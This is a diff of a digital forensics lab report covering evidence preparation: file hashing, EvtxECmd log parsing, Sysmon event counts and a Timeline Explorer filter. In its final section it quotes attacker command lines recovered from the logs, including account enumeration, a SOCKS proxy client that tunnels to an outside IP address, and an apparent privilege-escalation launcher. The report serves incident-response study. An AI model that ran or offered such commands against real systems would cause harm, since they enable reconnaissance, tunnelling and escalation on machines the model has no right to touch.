@@ -2,197 +2,131 @@
 
 ## 1. Overview
 
-Before starting the investigation, the forensic artifacts and required analysis tools were prepared.
+Before any analysis, the incident files were listed, hashed, and parsed into formats the investigation tools can read.
 
-The objective of this stage was to verify the integrity of the collected evidence, understand the available data sources, and prepare the environment for endpoint and network forensic analysis.
+Everything below is taken from the five screenshots in `Evidence/01-Preparation/`.
 
-## 2. Collected Forensic Artifacts
+## 2. Incident files
 
-The investigation environment contained the following files:
+`ls` on the working directory, `C:\Users\user\Desktop\Incident Files`:
 
-| Artifact | File Size | Description |
-|---|---:|---|
-| `capture.pcapng` | 17,479,060 bytes | Network packet capture |
-| `sysmon.evtx` | 3,215,360 bytes | Sysmon operational logs |
-| `windows.evtx` | 1,118,208 bytes | Windows Event Logs |
+| File | Size (bytes) | LastWriteTime |
+| --- | ---: | --- |
+| `capture.pcapng` | 17,479,060 | 6/21/2022 1:46 AM |
+| `sysmon.evtx` | 3,215,360 | 6/21/2022 1:30 AM |
+| `windows.evtx` | 1,118,208 | 6/21/2022 1:29 AM |
+| `sysmon.csv` | 3,617,463 | 11/3/2026 6:41 PM |
+| `windows.csv` | 230,908 | 11/3/2026 6:43 PM |
 
-These artifacts provide two primary sources of investigation data:
+The two CSV files are output, not evidence. Their timestamps are the day the parsing was done, while the three source files carry the `6/21/2022` timestamps from when they were collected.
 
-- Endpoint telemetry from Windows and Sysmon.
-- Network activity captured in the PCAP file.
+Two data sources come out of this: endpoint telemetry (`sysmon.evtx`, `windows.evtx`) and network traffic (`capture.pcapng`).
 
-## 3. Evidence Integrity Verification
+### Evidence
 
-### SHA256 Hash Calculation
+![Incident files](../../Evidence/01-Preparation/Incident-Files.png.png)
 
-Evidence integrity is an essential part of digital forensics. Hash values can be used to identify files and verify whether their contents have changed.
-
-The following PowerShell command was used to calculate the SHA256 hash of the network capture:
+## 3. Integrity hashes
 
 ```powershell
 Get-FileHash -Algorithm SHA256 .\capture.pcapng
+Get-FileHash -Algorithm SHA256 .\sysmon.evtx
+Get-FileHash -Algorithm SHA256 .\windows.evtx
 ```
 
-### Captured Hash
+| File | SHA256 |
+| --- | --- |
+| `capture.pcapng` | `CB3A1E6ACFB246F256FBFEFDB6F494941AA30A5A7C3F5258C3E63CFA27A23DC6` |
+| `sysmon.evtx` | `665DC3519C2C235188201B5A8594FEA205C3BCBC75193363B87D2837ACA3C91F` |
+| `windows.evtx` | `D0279D5292BC5825595115032820C978838678F4333B725998CFE9253E186D60` |
 
-| Attribute | Value |
-|---|---|
-| File | `capture.pcapng` |
-| Algorithm | SHA256 |
-| Hash | `CB3A1E6ACFB246F256FBFEFDB6F494941AA30A5A7C3F5258C3E63CFA27A23DC6` |
+The third command failed on its first run with `Cannot find path ... because it does not exist`, then succeeded when retyped. The failure is a typing error in the filename, not a missing file, and the hash above comes from the successful run.
 
-**Forensic Significance:**
+Hashing the artifacts records what was analysed. It does not by itself prove chain of custody, because the hashes were calculated on the analysis machine rather than at collection.
 
-SHA256 hashing provides a unique fingerprint for the collected artifact. Recalculating and comparing the hash at different investigation stages helps verify that the evidence has not been modified.
-
-Only the PCAP hash is documented here because it is the only hash value provided in the collected results.
-
-## 4. Investigation Toolset
-
-The tools were divided into two categories based on the data sources they analyze.
-
-### 4.1 Endpoint Forensics Tools
-
-| Tool | Purpose |
-|---|---|
-| EvtxECmd | Parse Windows Event Logs into structured formats. |
-| Timeline Explorer | Filter, search, and investigate exported event data. |
-| SysmonView | Visualize and correlate Sysmon events. |
-| Event Viewer | Inspect Windows Event Logs and export Sysmon logs into XML format. |
-
-### 4.2 Network Forensics Tools
-
-| Tool | Purpose |
-|---|---|
-| Wireshark | Inspect and analyze network packets and protocols. |
-| Brim | Search and investigate network activity using structured network logs. |
-
-## 5. Sysmon Log Parsing with EvtxECmd
-
-EvtxECmd, developed by Eric Zimmerman, was used to parse the original Sysmon EVTX file into CSV format.
-
-### Command Executed
-
-```powershell
-.\EvtxECmd.exe -f 'C:\Users\user\Desktop\Incident Files\sysmon.evtx' --csv 'C:\Users\user\Desktop\Incident Files' --csvf sysmon.csv
-```
-
-### Command Breakdown
-
-- `-f`: Specifies the source EVTX file.
-- `--csv`: Specifies the output directory.
-- `--csvf`: Defines the output CSV filename.
-
-### Parsing Results
-
-The parsing operation completed successfully.
-
-| Metric | Result |
-|---|---:|
-| Total Event Records | 2,559 |
-| Records Included | 2,559 |
-| Errors | 0 |
-| Events Dropped | 0 |
-
-### Event Distribution
-
-| Event ID | Count | Event Description |
-|---|---:|---|
-| 1 | 238 | Process Creation |
-| 2 | 2 | File Creation Time Changed |
-| 3 | 92 | Network Connection |
-| 5 | 3 | Process Terminated |
-| 8 | 3 | CreateRemoteThread |
-| 11 | 1,024 | File Created |
-| 12 | 186 | Registry Object Added/Deleted |
-| 13 | 869 | Registry Value Set |
-| 15 | 6 | File Stream Created |
-| 22 | 136 | DNS Query |
-
-### Important Observations
-
-The collected Sysmon logs contain several event types relevant to the investigation.
-
-Particular attention will be given to:
-
-- **Event ID 1:** Identifying process execution and parent-child relationships.
-- **Event ID 3:** Investigating network connections initiated by processes.
-- **Event ID 11:** Tracking files created during the incident.
-- **Event ID 13:** Identifying suspicious registry modifications.
-- **Event ID 22:** Investigating DNS queries and potential suspicious domain resolution.
-
-These events will help reconstruct the execution chain and correlate endpoint activity with network behavior.
-
-## 6. Timeline Analysis
-
-After parsing the EVTX file, the resulting `sysmon.csv` file was imported into Timeline Explorer.
-
-Timeline Explorer provides a graphical interface for navigating and filtering large volumes of event records.
-
-Its main capabilities include:
-
-- Filtering individual columns.
-- Searching for specific process names or strings.
-- Reviewing events chronologically.
-- Identifying related activities across different event records.
-
-This approach makes it easier to investigate suspicious processes and reconstruct the sequence of events.
-
-## 7. SysmonView Analysis
-
-SysmonView was used to visualize events associated with specific processes.
-
-### Preparation Steps
-
-1. Open Windows Event Viewer.
-2. Export the Sysmon event log into XML format.
-3. Launch SysmonView.
-4. Navigate to `File > Import Sysmon Event Logs`.
-5. Import the exported XML file.
-6. Search for a specific process using the left sidebar.
-7. Select the image path and session GUID to visualize the related events.
-
-### Investigation Value
-
-SysmonView simplifies process-related investigations by presenting correlated Sysmon events in a visual format.
-
-This is particularly useful when investigating processes such as `explorer.exe` and, later in this incident, `WinWord.exe` and its child processes.
-
-## 8. Preparation Summary
-
-The preparation stage established the forensic environment required for the investigation.
-
-The following activities were completed:
-
-- Identified the available forensic artifacts.
-- Calculated the SHA256 hash of the network capture.
-- Prepared endpoint and network investigation tools.
-- Parsed 2,559 Sysmon event records successfully.
-- Identified relevant Sysmon event types.
-- Prepared CSV and XML-based workflows for event analysis.
-- Established the tools required for process correlation and timeline reconstruction.
-
-**Investigation Status:** Preparation Completed – Ready for Initial Access Investigation.
-## 11. Investigation Evidence
-
-The following screenshots document the forensic preparation and initial log analysis process.
-
-### 11.1 Incident Files
-
-![Incident Files](../../Evidence/01-Preparation/Incident-Files.png.png)
-
-### 11.2 PCAP Integrity Verification
+### Evidence
 
 ![PCAP SHA256](../../Evidence/01-Preparation/PCAP-SHA256.png.png)
 
-### 11.3 EvtxECmd Analysis – Screenshot 1
+## 4. Parsing the event logs
 
-![EvtxECmd Results](../../Evidence/01-Preparation/EvtxECmd-Results.png%20(2).png)
+Both EVTX files were parsed with EvtxECmd 1.0.0 (Eric Zimmerman):
 
-### 11.4 EvtxECmd Analysis – Screenshot 2
+```powershell
+.\EvtxECmd.exe -f 'C:\Users\user\Desktop\Incident Files\sysmon.evtx' --csv 'C:\Users\user\Desktop\Incident Files' --csvf sysmon.csv
+.\EvtxECmd.exe -f 'C:\Users\user\Desktop\Incident Files\windows.evtx' --csv 'C:\Users\user\Desktop\Incident Files' --csvf windows.csv
+```
 
-![EvtxECmd Results](../../Evidence/01-Preparation/EvtxECmd-Results.png.png)
+Both runs printed `Warning: Administrator privileges not found!` and both completed with `Errors: 0` and `Events dropped: 0`.
 
-### 11.5 Timeline Analysis
+| Metric | `sysmon.evtx` | `windows.evtx` |
+| --- | ---: | ---: |
+| Event log records found | 2,559 | 198 |
+| Records included | 2,559 | 198 |
+| Chunk count | 42 | 2 |
+| Stored / Calculated CRC | `EAFDE57A` / `EAFDE57A` | `3E82D226` / `3E82D226` |
+| Latest timestamp | 2022-06-20 17:30:35.3630890 | 2022-06-20 17:29:29.5566918 |
+
+The matching stored and calculated CRC on both files is worth noting: the log chunks are internally consistent, which is what you want to see before relying on them.
+
+Both files end within about a minute of each other on `2022-06-20`, which sets the window for the whole incident.
+
+### Evidence
+
+![EvtxECmd results, sysmon](../../Evidence/01-Preparation/EvtxECmd-Results.png.png)
+
+![EvtxECmd results, windows](../../Evidence/01-Preparation/EvtxECmd-Results.png%20(2).png)
+
+## 5. Sysmon event distribution
+
+EvtxECmd's metrics for `sysmon.evtx`:
+
+| Event ID | Count | Event type |
+| ---: | ---: | --- |
+| 1 | 238 | Process creation |
+| 2 | 2 | A process changed a file creation time |
+| 3 | 92 | Network connection |
+| 5 | 3 | Process terminated |
+| 8 | 3 | CreateRemoteThread |
+| 11 | 1,024 | File created |
+| 12 | 186 | Registry object added or deleted |
+| 13 | 869 | Registry value set |
+| 15 | 6 | File stream created |
+| 22 | 136 | DNS query |
+
+The counts tell you where to spend the time. 238 process creations is a small enough set to read end to end, and the 136 DNS queries and 92 network connections give a matching view from the network side. The three CreateRemoteThread events (ID 8) are few enough to be specific and are worth finding early.
+
+## 6. Timeline Explorer
+
+`sysmon.csv` was loaded into Timeline Explorer 2.0.0.1. A first filter on `Event Id = 1` and `User Name = TEMPEST\benimaru` leaves 80 of the 2,559 rows visible, and the command lines in that view are already the story:
+
+```text
+"C:\Windows\system32\whoami.exe"
+"C:\Windows\system32\net.exe" users
+"C:\Windows\system32\net1 users
+"C:\Windows\system32\net.exe" localgroup administrators
+"C:\Windows\system32\net1 localgroup administrators
+"C:\Windows\system32\net.exe" user benimaru
+"C:\Windows\system32\net1 user benimaru
+"C:\Windows\system32\NETSTAT.EXE" -ano -p tcp
+"C:\Users\benimaru\Downloads\ch.exe" client 167.71.199.191:8080 R:socks
+"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" whoami /priv
+"C:\Windows\system32\whoami.exe" /priv
+"C:\Users\benimaru\Downloads\spf.exe" -c C:\ProgramData\final.exe
+```
+
+Read as a sequence, these are account and group enumeration, a listening-port check, a SOCKS proxy client pointed at `167.71.199.191:8080`, a privilege check, and a second executable handed a payload path. The account `TEMPEST\benimaru` runs all of it.
+
+### Evidence
 
 ![Timeline Explorer](../../Evidence/01-Preparation/Timeline-Analysis.png.png)
+
+## 7. What preparation established
+
+* Three source artifacts, sized and hashed, plus the two parsed CSVs.
+* A clean parse of 2,559 Sysmon records and 198 Windows event records, no drops.
+* An incident window ending `2022-06-20 17:30`.
+* One user account, `TEMPEST\benimaru`, present in the suspicious activity.
+* A short list of command lines that point at the rest of the investigation.
+
+The parse only makes the data readable. It does not answer how the machine was entered, which is the next stage.
